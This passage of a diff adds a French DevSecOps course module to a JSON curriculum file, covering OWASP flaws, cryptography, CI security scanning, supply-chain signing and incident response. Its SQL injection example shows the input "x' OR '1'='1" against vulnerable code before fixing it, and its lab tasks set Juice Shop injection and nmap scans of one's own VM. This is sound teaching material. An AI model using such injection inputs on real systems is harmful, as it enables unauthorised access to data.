@@ -4977,6 +4977,687 @@
           ]
         }
       ]
+    },
+    {
+      "id": "cybersecurite",
+      "label": "Cybersécurité — DevSecOps",
+      "description": "Triade DIC, menaces et risques, défense en profondeur, Zero Trust, MITRE ATT&CK, OWASP Top 10, injections, XSS, SSRF, hachage, chiffrement, MFA, OIDC, threat modeling STRIDE, SAST, DAST, scan IaC, SBOM, CVSS, EPSS, Cosign, SLSA, SIEM, durcissement, réponse à incident",
+      "resume": "Le DevSecOps fait de la sécurité une partie du travail de chacun, du premier commit à la production. Tu vas apprendre à penser comme un défenseur, reconnaître les failles web les plus courantes, utiliser correctement le chiffrement et l'identité, outiller la sécurité dans le pipeline, protéger la chaîne d'approvisionnement logicielle, puis détecter et gérer un incident.",
+      "icon": "shield-check",
+      "couleur": "#BE123C",
+      "priorite": "P2",
+      "lien_cours": "https://www.stephane-robert.info/docs/devops/fondamentaux/",
+      "concepts_cles": [
+        "triade DIC",
+        "risque",
+        "défense en profondeur",
+        "Zero Trust",
+        "OWASP Top 10",
+        "injection",
+        "XSS",
+        "hachage",
+        "chiffrement",
+        "MFA",
+        "STRIDE",
+        "SAST",
+        "DAST",
+        "SBOM",
+        "CVSS",
+        "signature",
+        "SIEM",
+        "réponse à incident"
+      ],
+      "sous_modules": [
+        {
+          "id": "sec-fondamentaux",
+          "label": "Penser comme un défenseur",
+          "resume": "Les mots et les réflexes de base : ce qu'on protège (disponibilité, intégrité, confidentialité), la différence entre menace, vulnérabilité et risque, et les principes qui guident toutes les décisions de sécurité.",
+          "comprendre": {
+            "objectifs": [
+              "Expliquer la triade DIC avec des exemples concrets",
+              "Distinguer menace, vulnérabilité, risque et attaque",
+              "Appliquer défense en profondeur, moindre privilège et Zero Trust",
+              "Situer une attaque dans ses grandes phases avec MITRE ATT&CK"
+            ],
+            "notions": [
+              {
+                "titre": "Ce que l’on protège : la triade DIC",
+                "texte": "Disponibilité : le service répond quand on en a besoin (une attaque par déni de service la vise). Intégrité : les données ne sont pas modifiées sans droit (un pirate qui change un prix). Confidentialité : seules les bonnes personnes lisent (une fuite de base clients). On y ajoute la traçabilité : savoir qui a fait quoi.",
+                "codex": "triade-dic"
+              },
+              {
+                "titre": "Menace, vulnérabilité, risque",
+                "texte": "Une vulnérabilité est une faiblesse (un port SSH ouvert avec mot de passe faible). Une menace est quelqu'un ou quelque chose qui peut l'exploiter (un robot qui teste des mots de passe). Le risque combine la probabilité et l'impact. On ne supprime pas tous les risques : on traite d'abord les plus probables et les plus graves.",
+                "codex": "menace-risque"
+              },
+              {
+                "titre": "Trois principes qui guident tout",
+                "texte": "Défense en profondeur : plusieurs couches indépendantes, pour qu'une seule faille ne suffise pas. Moindre privilège : chaque personne, service ou pipeline n'a que les droits dont il a besoin. Zero Trust : on ne fait pas confiance au réseau interne, chaque accès est authentifié et vérifié.",
+                "codex": "defense-profondeur"
+              },
+              {
+                "titre": "Comment se déroule une attaque",
+                "texte": "Une attaque suit des étapes : reconnaissance, accès initial (phishing, faille, identifiant volé), exécution, persistance, élévation de privilèges, déplacement latéral, puis vol ou chiffrement des données. MITRE ATT&CK catalogue ces tactiques et techniques : il sert à savoir ce qu'on détecte et ce qui nous échappe.",
+                "codex": "mitre-attack"
+              }
+            ],
+            "schema": {
+              "titre": "Les grandes phases d’une attaque",
+              "etapes": [
+                "Reconnaissance",
+                "Accès initial",
+                "Persistance et élévation",
+                "Déplacement latéral",
+                "Impact : vol, chiffrement, panne"
+              ]
+            },
+            "exemple": {
+              "legende": "Un risque décrit simplement, avec ses couches de défense",
+              "code": "Actif        : base clients (confidentialité : forte)\nVulnérabilité: dump SQL de sauvegarde dans un bucket public\nMenace       : robots qui listent les buckets ouverts\nProbabilité  : élevée     Impact : élevé  → risque CRITIQUE\nCouches      : 1. bucket privé par défaut (politique)\n               2. sauvegarde chiffrée (clé dans un KMS)\n               3. alerte si un bucket devient public\n               4. accès en lecture limité au rôle de restauration"
+            },
+            "a_retenir": "La sécurité, c'est gérer des risques, pas tout bloquer. Superpose des couches indépendantes, donne le minimum de droits, et vérifie chaque accès au lieu de faire confiance au réseau.",
+            "a_reproduire": [
+              "Choisis un de tes projets et écris trois risques au format actif, vulnérabilité, menace, impact.",
+              "Lance nmap -sV sur ta propre VM de lab et liste ce qu'elle expose : chaque port ouvert est une surface d'attaque.",
+              "Parcours une technique de MITRE ATT&CK (par exemple T1110, force brute) et note comment tu la détecterais.",
+              "Suis le premier module du MOOC SecNumacadémie de l'ANSSI."
+            ],
+            "securite": {
+              "texte": "N'attaque jamais un système qui ne t'appartient pas ou sans autorisation écrite : même un simple scan peut être illégal. Entraîne-toi sur tes VM, des labs dédiés et des applications volontairement vulnérables.",
+              "codex": "menace-risque"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Menace, risque, vulnérabilité, attaque",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/menaces-risques/"
+            },
+            {
+              "type": "cours",
+              "titre": "Défense en profondeur",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/concepts/defense-profondeur/"
+            },
+            {
+              "type": "cours",
+              "titre": "Moindre privilège",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/concepts/moindre-privilege/"
+            },
+            {
+              "type": "cours",
+              "titre": "Zero Trust",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/concepts/zerotrust/"
+            },
+            {
+              "type": "cours",
+              "titre": "Les phases d'une cyberattaque",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/menaces/phases/"
+            },
+            {
+              "type": "doc",
+              "titre": "MITRE ATT&CK (en anglais)",
+              "source": "MITRE",
+              "url": "https://attack.mitre.org/"
+            },
+            {
+              "type": "doc",
+              "titre": "Guide d'hygiène informatique",
+              "source": "ANSSI",
+              "url": "https://cyber.gouv.fr/publications/guide-dhygiene-informatique"
+            },
+            {
+              "type": "lab",
+              "titre": "MOOC SecNumacadémie (gratuit, en français)",
+              "source": "ANSSI",
+              "url": "https://secnumacademie.gouv.fr/"
+            }
+          ]
+        },
+        {
+          "id": "sec-web",
+          "label": "Les failles web : OWASP Top 10",
+          "resume": "Les failles les plus exploitées dans les applications web : contrôle d'accès cassé, injections, XSS, SSRF et mauvaises configurations. Tu sauras les reconnaître dans du code ou une requête, et les corriger.",
+          "comprendre": {
+            "objectifs": [
+              "Citer les grandes catégories de l'OWASP Top 10",
+              "Repérer une injection SQL ou de commande et la corriger avec des requêtes paramétrées",
+              "Reconnaître un contrôle d'accès cassé (IDOR) et une XSS",
+              "Comprendre pourquoi une SSRF est dangereuse dans le cloud"
+            ],
+            "notions": [
+              {
+                "titre": "L'OWASP Top 10",
+                "texte": "L'OWASP publie la liste des dix risques les plus fréquents des applications web. L'édition 2025 place en tête le contrôle d'accès cassé, puis les mauvaises configurations, et ajoute les failles de la chaîne d'approvisionnement logicielle. C'est la référence commune entre développeurs, ops et équipes sécurité.",
+                "codex": "owasp-top-10"
+              },
+              {
+                "titre": "Contrôle d'accès cassé",
+                "texte": "L'application vérifie que tu es connecté, mais pas que la ressource t'appartient. Changer /factures/1042 en /factures/1043 affiche la facture d'un autre client : c'est une IDOR. La vérification doit se faire côté serveur, à chaque requête, sur l'objet demandé.",
+                "codex": "controle-acces"
+              },
+              {
+                "titre": "Injections",
+                "texte": "Une donnée de l'utilisateur est collée dans une commande interprétée : requête SQL, commande shell, requête LDAP. Avec ' OR '1'='1 dans un champ, la requête change de sens. La parade : des requêtes paramétrées, jamais de concaténation, et éviter le shell avec des entrées externes.",
+                "codex": "injection"
+              },
+              {
+                "titre": "XSS et SSRF",
+                "texte": "XSS : du JavaScript envoyé par un attaquant s'exécute dans le navigateur d'une victime (vol de session). Parade : échapper l'affichage et poser une Content-Security-Policy. SSRF : le serveur va chercher une URL fournie par l'utilisateur, et l'attaquant lui fait appeler un service interne, comme l'API de métadonnées du cloud qui distribue des identifiants.",
+                "codex": "xss"
+              }
+            ],
+            "schema": {
+              "titre": "Où se cachent les failles",
+              "etapes": [
+                "Entrée de l'utilisateur",
+                "Validation côté serveur",
+                "Requête paramétrée",
+                "Vérification des droits sur l’objet",
+                "Affichage échappé"
+              ]
+            },
+            "exemple": {
+              "legende": "Une injection SQL et sa correction en Python",
+              "code": "# Vulnérable : la saisie devient du SQL\nnom = request.args['nom']\ncur.execute(f\"SELECT * FROM clients WHERE nom = '{nom}'\")\n# nom = \"x' OR '1'='1\"  → renvoie tous les clients\n\n# Corrigé : requête paramétrée, la saisie reste une donnée\ncur.execute(\"SELECT * FROM clients WHERE nom = %s\", (nom,))"
+            },
+            "a_retenir": "Toute donnée qui vient de l'extérieur est hostile tant qu'elle n'est pas validée. Paramètre tes requêtes, échappe l'affichage, et vérifie côté serveur que l'utilisateur a le droit d'accéder à chaque objet.",
+            "a_reproduire": [
+              "Lance OWASP Juice Shop dans Docker (docker run -p 3000:3000 bkimminich/juice-shop) et trouve une injection SQL sur la page de connexion.",
+              "Fais les labs SQL injection et Access control de la Web Security Academy de PortSwigger.",
+              "Dans un petit script Python avec SQLite, écris une requête concaténée, exploite-la, puis corrige-la avec un paramètre.",
+              "Regarde les en-têtes de sécurité d'un site avec curl -I et repère Content-Security-Policy et Strict-Transport-Security."
+            ],
+            "securite": {
+              "texte": "Un WAF ou un scanner ne remplacent pas un code correct : ils filtrent une partie des attaques connues. La correction se fait dans le code, puis un test automatisé empêche la faille de revenir.",
+              "codex": "owasp-top-10"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "OWASP Top 10 2025 appliqué au DevSecOps",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/owasp-top-10-devsecops/"
+            },
+            {
+              "type": "cours",
+              "titre": "Sécurisez vos applications web avec l'OWASP",
+              "source": "OpenClassrooms",
+              "url": "https://openclassrooms.com/fr/courses/6179306-securisez-vos-applications-web-avec-l-owasp"
+            },
+            {
+              "type": "doc",
+              "titre": "OWASP Top 10:2025 (en anglais)",
+              "source": "OWASP",
+              "url": "https://owasp.org/Top10/2025/"
+            },
+            {
+              "type": "doc",
+              "titre": "OWASP Cheat Sheet Series (en anglais)",
+              "source": "OWASP",
+              "url": "https://cheatsheetseries.owasp.org/"
+            },
+            {
+              "type": "lab",
+              "titre": "Web Security Academy : labs gratuits (en anglais)",
+              "source": "PortSwigger",
+              "url": "https://portswigger.net/web-security/all-labs"
+            },
+            {
+              "type": "lab",
+              "titre": "OWASP Juice Shop : une appli volontairement vulnérable",
+              "source": "OWASP",
+              "url": "https://owasp.org/www-project-juice-shop/"
+            }
+          ]
+        },
+        {
+          "id": "sec-crypto-identite",
+          "label": "Chiffrement, mots de passe et identité",
+          "resume": "Hachage ou chiffrement, symétrique ou asymétrique, comment stocker un mot de passe, et comment une application vérifie qui tu es avec MFA, OIDC et des jetons JWT.",
+          "comprendre": {
+            "objectifs": [
+              "Choisir entre hachage, chiffrement symétrique et asymétrique",
+              "Stocker un mot de passe correctement (Argon2, bcrypt, sel)",
+              "Expliquer l'intérêt du MFA et ses variantes",
+              "Lire un jeton JWT et comprendre le flux OIDC"
+            ],
+            "notions": [
+              {
+                "titre": "Hacher n’est pas chiffrer",
+                "texte": "Un hachage (SHA-256) transforme une donnée en empreinte de taille fixe, sans retour possible : il sert à vérifier l'intégrité. Le chiffrement est réversible avec une clé : il protège la confidentialité. Encoder en Base64 ne protège rien : n'importe qui peut décoder.",
+                "codex": "hachage"
+              },
+              {
+                "titre": "Symétrique, asymétrique, certificats",
+                "texte": "Symétrique (AES) : la même clé chiffre et déchiffre, c'est rapide. Asymétrique (RSA, Ed25519) : une clé publique chiffre ou vérifie, la clé privée déchiffre ou signe. TLS combine les deux : l'asymétrique échange une clé, le symétrique chiffre le trafic. Un certificat lie une clé publique à un nom, signé par une autorité.",
+                "codex": "chiffrement"
+              },
+              {
+                "titre": "Stocker un mot de passe",
+                "texte": "On ne stocke jamais un mot de passe en clair ni chiffré : on stocke un hachage lent et salé, avec Argon2id ou bcrypt. Le sel, unique par compte, rend inutiles les tables précalculées. MD5 et SHA-256 seuls sont trop rapides : une carte graphique en teste des milliards par seconde.",
+                "codex": "hachage"
+              },
+              {
+                "titre": "Identité : MFA, OIDC et JWT",
+                "texte": "Le MFA demande deux preuves de nature différente (ce que tu sais, ce que tu as, ce que tu es) ; les clés FIDO2 résistent au phishing, pas les SMS. OIDC délègue la connexion à un fournisseur d'identité, qui renvoie un jeton JWT signé : l'application vérifie la signature, l'émetteur, l'audience et l'expiration avant de faire confiance.",
+                "codex": "oidc-jwt"
+              }
+            ],
+            "schema": {
+              "titre": "Quel outil pour quel besoin",
+              "etapes": [
+                "Vérifier l’intégrité : hachage",
+                "Stocker un mot de passe : Argon2id",
+                "Chiffrer des données : AES",
+                "Échanger ou signer : clé publique",
+                "Prouver son identité : MFA, OIDC"
+              ]
+            },
+            "exemple": {
+              "legende": "Hacher, chiffrer, signer en ligne de commande",
+              "code": "# Empreinte d'un fichier (intégrité)\nsha256sum app.tar.gz\n\n# Chiffrement symétrique d'une sauvegarde\nopenssl enc -aes-256-gcm -pbkdf2 -in dump.sql -out dump.sql.enc\n\n# Paire de clés et signature\nssh-keygen -t ed25519 -f ~/.ssh/signature\nssh-keygen -Y sign -f ~/.ssh/signature -n file app.tar.gz\n\n# Lire le contenu (non chiffré !) d'un JWT\ncut -d. -f2 <<< \"$JWT\" | base64 -d 2>/dev/null"
+            },
+            "a_retenir": "Hachage pour l'intégrité, chiffrement pour la confidentialité, signature pour prouver l'origine. Les mots de passe se hachent lentement avec un sel, et l'identité se vérifie avec plusieurs facteurs et des jetons dont on contrôle la signature.",
+            "a_reproduire": [
+              "Calcule le sha256sum d'un fichier, modifie un caractère et compare les deux empreintes.",
+              "Chiffre puis déchiffre un fichier avec openssl enc, puis essaie avec un mauvais mot de passe.",
+              "Hache un mot de passe avec Argon2 en Python (pip install argon2-cffi) et observe que deux hachages du même mot diffèrent.",
+              "Décode un JWT sur ton poste (cut et base64 -d) et repère les champs iss, aud et exp."
+            ],
+            "securite": {
+              "texte": "N'invente jamais ton propre algorithme de chiffrement et ne le code pas toi-même : utilise des bibliothèques reconnues et à jour. Les clés vont dans un gestionnaire de secrets ou un KMS, jamais dans le dépôt.",
+              "codex": "chiffrement"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Chiffrement : au repos, en transit et gestion des clés",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/fondamentaux/chiffrement-fondamentaux-rest-transit/"
+            },
+            {
+              "type": "cours",
+              "titre": "IAM : identités et permissions",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/cloud/securite/iam/"
+            },
+            {
+              "type": "cours",
+              "titre": "Vault PKI : générer des certificats",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/secrets/hashicorp-vault/pki/"
+            },
+            {
+              "type": "cours",
+              "titre": "Diagnostic TLS avec openssl",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/reseaux/fondamentaux/tls-diagnostic/"
+            },
+            {
+              "type": "doc",
+              "titre": "Stocker les mots de passe (en anglais)",
+              "source": "OWASP",
+              "url": "https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html"
+            },
+            {
+              "type": "lab",
+              "titre": "Web Security Academy : labs gratuits (en anglais)",
+              "source": "PortSwigger",
+              "url": "https://portswigger.net/web-security/all-labs"
+            }
+          ]
+        },
+        {
+          "id": "sec-shift-left",
+          "label": "La sécurité dès la conception",
+          "resume": "Trouver les problèmes le plus tôt possible : modéliser les menaces avec STRIDE, puis outiller chaque étape avec la détection de secrets, le SAST, le SCA, le scan d'infrastructure et le DAST, sans noyer l'équipe sous les alertes.",
+          "comprendre": {
+            "objectifs": [
+              "Mener un atelier de threat modeling avec STRIDE",
+              "Placer chaque outil au bon moment : pre-commit, CI, préproduction",
+              "Différencier SAST, SCA, DAST et scan d'IaC",
+              "Trier les résultats : vrai, faux positif, risque accepté"
+            ],
+            "notions": [
+              {
+                "titre": "Shift-left : plus tôt, moins cher",
+                "texte": "Corriger une faille au moment de la conception coûte quelques minutes ; en production, c'est un incident. Le shift-left place des contrôles à chaque étape : conception, poste du développeur, merge request, préproduction. La sécurité devient un retour rapide, pas un audit à la fin.",
+                "codex": "threat-modeling"
+              },
+              {
+                "titre": "Threat modeling avec STRIDE",
+                "texte": "On dessine le système (flux de données, frontières de confiance) puis on se pose six questions : usurpation d'identité (Spoofing), altération (Tampering), répudiation, fuite d'information, déni de service, élévation de privilèges. Chaque menace retenue devient une tâche ou un test.",
+                "codex": "threat-modeling"
+              },
+              {
+                "titre": "Les familles d’outils",
+                "texte": "Détection de secrets (Gitleaks) en pre-commit et en CI. SAST (Semgrep) : lit le code source. SCA (Trivy, Grype) : cherche les CVE des dépendances. Scan d'IaC (Checkov, Trivy config) : repère un bucket public dans Terraform. DAST (OWASP ZAP) : attaque l'application qui tourne, en préproduction.",
+                "codex": "dast"
+              },
+              {
+                "titre": "Des alertes utiles",
+                "texte": "Un outil qui crie sur tout est vite ignoré. On bloque la merge request seulement sur les problèmes graves et nouveaux, on documente les faux positifs avec une justification, et on suit le reste dans un backlog avec un délai selon la gravité.",
+                "codex": "sast"
+              }
+            ],
+            "schema": {
+              "titre": "Un contrôle à chaque étape",
+              "etapes": [
+                "Conception : STRIDE",
+                "Poste : pre-commit Gitleaks",
+                "Merge request : SAST, SCA, scan IaC",
+                "Préproduction : DAST",
+                "Production : surveillance"
+              ]
+            },
+            "exemple": {
+              "legende": "Des contrôles de sécurité dans GitLab CI",
+              "code": "stages: [test, securite, deploy]\n\nsecrets:\n  stage: securite\n  image: zricethezav/gitleaks:latest\n  script: [\"gitleaks detect --source . --redact\"]\n\nsast:\n  stage: securite\n  image: semgrep/semgrep\n  script: [\"semgrep scan --config auto --error\"]\n\niac:\n  stage: securite\n  image: bridgecrew/checkov\n  script: [\"checkov -d infra/ --compact --soft-fail-on LOW\"]\n\ndependances:\n  stage: securite\n  image: aquasec/trivy\n  script: [\"trivy fs --severity HIGH,CRITICAL --exit-code 1 .\"]"
+            },
+            "a_retenir": "La sécurité la moins chère est celle qu'on trouve à la conception. Chaque outil a son moment et son rôle, et un contrôle n'est utile que si quelqu'un traite ses résultats.",
+            "a_reproduire": [
+              "Dessine les flux de données d'une petite appli (navigateur, API, base) et trouve une menace par lettre de STRIDE.",
+              "Installe Gitleaks en hook pre-commit, ajoute un faux jeton AWS dans un fichier et vérifie que le commit est bloqué.",
+              "Lance checkov -d sur un dossier Terraform qui crée un bucket et corrige deux alertes.",
+              "Lance un scan de base OWASP ZAP (zap-baseline.py) contre Juice Shop et lis le rapport."
+            ],
+            "securite": {
+              "texte": "Les outils de sécurité ont eux-mêmes accès à ton code et parfois à des secrets : utilise des images officielles épinglées par version, et ne publie pas les rapports de vulnérabilités dans un endroit public.",
+              "codex": "detection-secrets"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Shift-Left : détecter au plus tôt",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/shift-left-securite/"
+            },
+            {
+              "type": "cours",
+              "titre": "Threat modeling avec STRIDE",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/threat-modeling-stride/"
+            },
+            {
+              "type": "cours",
+              "titre": "Tests de sécurité automatisés",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/tests-securite/"
+            },
+            {
+              "type": "cours",
+              "titre": "SAST : analyser le code source",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/analyser-code/sast/"
+            },
+            {
+              "type": "cours",
+              "titre": "DAST : tester une application en fonctionnement",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/analyser-code/dast/"
+            },
+            {
+              "type": "cours",
+              "titre": "Checkov : scanner l'infrastructure as code",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/outils/checkov/"
+            },
+            {
+              "type": "cours",
+              "titre": "Gitleaks : détecter les secrets",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/analyser-code/gitleaks/"
+            },
+            {
+              "type": "doc",
+              "titre": "OWASP ZAP : premiers pas (en anglais)",
+              "source": "OWASP",
+              "url": "https://www.zaproxy.org/getting-started/"
+            },
+            {
+              "type": "lab",
+              "titre": "OWASP Juice Shop : une appli volontairement vulnérable",
+              "source": "OWASP",
+              "url": "https://owasp.org/www-project-juice-shop/"
+            },
+            {
+              "type": "lab",
+              "titre": "Fil rouge DevSecOps : notes-api de V0 à V11",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/implementation/projets-fil-rouge-devsecops/"
+            }
+          ]
+        },
+        {
+          "id": "sec-supply-chain",
+          "label": "Protéger la chaîne logicielle",
+          "resume": "Ton application, c'est surtout le code des autres : dépendances, images de base, actions de CI. Tu sauras produire un SBOM, prioriser les CVE avec CVSS et EPSS, signer et vérifier un artefact, et éviter les pièges des dépendances.",
+          "comprendre": {
+            "objectifs": [
+              "Produire et lire un SBOM",
+              "Prioriser une CVE avec CVSS, EPSS et le catalogue KEV",
+              "Signer et vérifier une image avec Cosign",
+              "Se protéger du typosquatting, de la confusion de dépendances et des versions mouvantes"
+            ],
+            "notions": [
+              {
+                "titre": "Le SBOM : la liste des ingrédients",
+                "texte": "Un SBOM (Software Bill of Materials) liste chaque composant d'un logiciel avec sa version, aux formats CycloneDX ou SPDX. Syft ou Trivy le génèrent. Le jour où une faille comme Log4Shell sort, il répond en minutes à la question : sommes-nous touchés, et où ?",
+                "codex": "sbom"
+              },
+              {
+                "titre": "Prioriser les vulnérabilités",
+                "texte": "Le score CVSS mesure la gravité théorique (sur 10). L'EPSS estime la probabilité d'exploitation dans les 30 jours. Le catalogue KEV de la CISA liste les failles déjà exploitées. Une CVE critique dans une bibliothèque jamais appelée passe après une CVE moyenne exploitée sur un service exposé.",
+                "codex": "cvss-epss"
+              },
+              {
+                "titre": "Signer et prouver l’origine",
+                "texte": "Cosign (projet Sigstore) signe une image par son digest ; le cluster vérifie la signature avant de la lancer, par exemple avec Kyverno. SLSA définit des niveaux de garantie sur la façon dont un artefact a été construit : build automatisé, isolé, avec une provenance signée.",
+                "codex": "signature-artefacts"
+              },
+              {
+                "titre": "Les pièges des dépendances",
+                "texte": "Typosquatting : un paquet « reqeusts » malveillant. Confusion de dépendances : un paquet public qui porte le nom d'un paquet interne. Version mouvante : un tag latest ou une action de CI non épinglée qui change sous tes pieds. Parade : fichiers de verrouillage, épinglage par digest ou SHA, registre interne.",
+                "codex": "sbom"
+              }
+            ],
+            "schema": {
+              "titre": "De la source à la production",
+              "etapes": [
+                "Dépendances verrouillées",
+                "Build dans la CI",
+                "SBOM et scan",
+                "Signature Cosign",
+                "Vérification à l’admission"
+              ]
+            },
+            "exemple": {
+              "legende": "SBOM, scan et signature d’une image",
+              "code": "IMG=registry.gitlab.com/equipe/api@sha256:4f9c…\n\n# Inventaire des composants\nsyft $IMG -o cyclonedx-json > sbom.json\n\n# Vulnérabilités à partir du SBOM\ngrype sbom:sbom.json --fail-on high\n\n# Signature sans clé (identité OIDC de la CI)\ncosign sign --yes $IMG\ncosign attest --yes --type cyclonedx --predicate sbom.json $IMG\n\n# Vérification avant déploiement\ncosign verify $IMG \\\n  --certificate-identity-regexp 'https://gitlab.com/equipe/.*' \\\n  --certificate-oidc-issuer https://gitlab.com"
+            },
+            "a_retenir": "Sache ce que tu livres (SBOM), traite d'abord ce qui est réellement exploité et exposé, épingle tes versions, et ne déploie que ce que ta CI a signé.",
+            "a_reproduire": [
+              "Génère le SBOM d'une image avec syft ou trivy image --format cyclonedx et cherche la version d'OpenSSL dedans.",
+              "Prends une CVE remontée par Trivy et regarde son score CVSS, son EPSS sur first.org et sa présence dans le catalogue KEV.",
+              "Signe une image de ton registre de lab avec cosign generate-key-pair puis cosign sign, et vérifie-la.",
+              "Remplace dans un Dockerfile FROM node:latest par une version épinglée par digest."
+            ],
+            "securite": {
+              "texte": "Le pipeline est une cible de choix : il a accès au code, aux secrets et à la production. Limite ses droits, épingle les actions et images qu'il utilise, et protège les branches qui déclenchent un déploiement.",
+              "codex": "signature-artefacts"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Supply chain logicielle : SBOM, SLSA, Sigstore",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/supply-chain-security/"
+            },
+            {
+              "type": "cours",
+              "titre": "Vérifier ce que contient une image, et qui l'a signée",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurisation/supply-chain-images/"
+            },
+            {
+              "type": "cours",
+              "titre": "Comprendre CVE, CVSS et EPSS pour prioriser",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/analyser-code/cve/"
+            },
+            {
+              "type": "cours",
+              "titre": "Gestion des vulnérabilités : du triage au patch",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/implementation/gestion-vulnerabilites-cve/"
+            },
+            {
+              "type": "cours",
+              "titre": "SCA : les vulnérabilités des dépendances",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/analyser-code/sca/"
+            },
+            {
+              "type": "doc",
+              "titre": "Catalogue KEV des failles exploitées (en anglais)",
+              "source": "CISA",
+              "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+            },
+            {
+              "type": "doc",
+              "titre": "Sigstore et Cosign (en anglais)",
+              "source": "Sigstore",
+              "url": "https://docs.sigstore.dev/"
+            },
+            {
+              "type": "doc",
+              "titre": "SLSA (en anglais)",
+              "source": "OpenSSF",
+              "url": "https://slsa.dev/"
+            },
+            {
+              "type": "lab",
+              "titre": "Fil rouge DevSecOps : notes-api de V0 à V11",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/implementation/projets-fil-rouge-devsecops/"
+            }
+          ]
+        },
+        {
+          "id": "sec-detection",
+          "label": "Détecter et répondre aux incidents",
+          "resume": "Aucune défense n'est parfaite : il faut voir l'attaque et savoir réagir. Durcir et auditer un serveur, centraliser des journaux utiles, reconnaître une attaque dans les logs, puis suivre une réponse à incident calme et méthodique.",
+          "comprendre": {
+            "objectifs": [
+              "Durcir et auditer un serveur avec les CIS Benchmarks et Lynis",
+              "Savoir quels journaux garder et pourquoi les centraliser",
+              "Reconnaître une force brute, un scan ou une exfiltration dans des logs",
+              "Suivre les étapes d'une réponse à incident et écrire un postmortem"
+            ],
+            "notions": [
+              {
+                "titre": "Durcir et auditer",
+                "texte": "Durcir, c'est réduire la surface d'attaque : services inutiles arrêtés, SSH par clé uniquement, mises à jour automatiques, pare-feu fermé par défaut. Les CIS Benchmarks et le guide ANSSI BP-028 listent les réglages ; Lynis ou OpenSCAP mesurent l'écart et donnent un score.",
+                "codex": "durcissement"
+              },
+              {
+                "titre": "Des journaux utiles et centralisés",
+                "texte": "Un attaquant efface les journaux de la machine compromise : on les envoie ailleurs. On garde les connexions, les commandes sudo, les changements de droits, les appels à l'API cloud et Kubernetes. Horodatage synchronisé (NTP), durée de conservation définie, accès en lecture seule.",
+                "codex": "siem"
+              },
+              {
+                "titre": "Détecter",
+                "texte": "Un SIEM (Wazuh, Elastic) corrèle les journaux et lève des alertes : 500 échecs SSH en une minute, une connexion depuis un pays inhabituel, un shell ouvert dans un conteneur (Falco). CrowdSec ou fail2ban bloquent automatiquement les adresses qui attaquent. Une bonne alerte dit quoi faire.",
+                "codex": "siem"
+              },
+              {
+                "titre": "Répondre à un incident",
+                "texte": "Préparer (contacts, accès, runbooks), détecter et qualifier, contenir (isoler la machine, révoquer les clés), éradiquer (supprimer la cause), restaurer depuis une source saine, puis tirer les leçons dans un postmortem sans reproches. Garde les preuves : ne réinstalle pas avant d'avoir copié disques et journaux.",
+                "codex": "reponse-incident"
+              }
+            ],
+            "schema": {
+              "titre": "Les étapes d’une réponse à incident",
+              "etapes": [
+                "Préparer",
+                "Détecter et qualifier",
+                "Contenir",
+                "Éradiquer",
+                "Restaurer",
+                "Retour d’expérience"
+              ]
+            },
+            "exemple": {
+              "legende": "Repérer une force brute SSH et durcir le serveur",
+              "code": "# Les adresses qui échouent le plus\njournalctl -u ssh --since today | grep 'Failed password' \\\n  | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head\n\n# /etc/ssh/sshd_config.d/durcir.conf\nPermitRootLogin no\nPasswordAuthentication no\nMaxAuthTries 3\nAllowGroups ssh-users\n\n# Audit global du serveur\nsudo lynis audit system --quick"
+            },
+            "a_retenir": "Pars du principe que tu seras attaqué : durcis pour réduire la surface, centralise des journaux qu'on ne peut pas effacer, et prépare la réponse avant d'en avoir besoin. Pendant un incident, on contient d'abord, on garde les preuves, et on apprend ensuite.",
+            "a_reproduire": [
+              "Lance lynis audit system sur ta VM, note ton score puis applique trois suggestions et relance.",
+              "Durcis SSH (pas de root, clé uniquement) et vérifie avec ssh -o PreferredAuthentications=password que le mot de passe est refusé.",
+              "Installe CrowdSec ou fail2ban, simule des échecs de connexion depuis une autre VM et regarde l'adresse se faire bannir.",
+              "Écris le runbook d'un incident « clé d'API publiée sur GitHub » : qui prévenir, quoi révoquer, quoi vérifier."
+            ],
+            "securite": {
